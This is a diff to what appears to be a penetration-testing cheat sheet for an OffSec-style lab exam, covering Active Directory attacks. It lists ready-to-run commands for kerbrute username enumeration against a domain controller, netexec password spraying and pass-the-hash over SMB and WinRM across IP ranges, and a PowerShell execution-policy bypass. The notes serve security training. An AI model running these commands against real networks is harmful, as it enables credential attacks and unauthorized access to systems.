@@ -152,10 +152,11 @@ or  when you don't have user info
 #### Try kerbrute   
 kerbrute  -domain hokkaido-aerospace.com -dc-ip 192.168.184.40 -users /usr/share/seclists/Usernames/xato-net-10-million-usernames.txt -t 100
 
-#### Use username, password or hash info
-netexec smb 192.168.1.0-28 -u username -p password --continue-on-success
-netexec winrm 192.168.1.0-28 -u username -p password --local-auth
-netexec smb 192.168.1.0-28 -u ~/file_containing_usernames -p ~/file_containing_passwords 
+#### Use username, password or hash info (Should try BOTH with and without --local-auth)
+`netexec smb 10.10.166.20-28 -d offsec.exam -u username -H :<NTML hash>  --continue-on-success`
+`netexec smb 192.168.1.0-28 -u username -p password --continue-on-success`
+`netexec winrm 192.168.1.0-28 -u username -p password --local-auth`
+`netexec smb 192.168.1.0-28 -u ~/file_containing_usernames -p ~/file_containing_passwords `
 
 #### must run in a domain user. otherwise it will output error msg.
 powershell -ep bypass
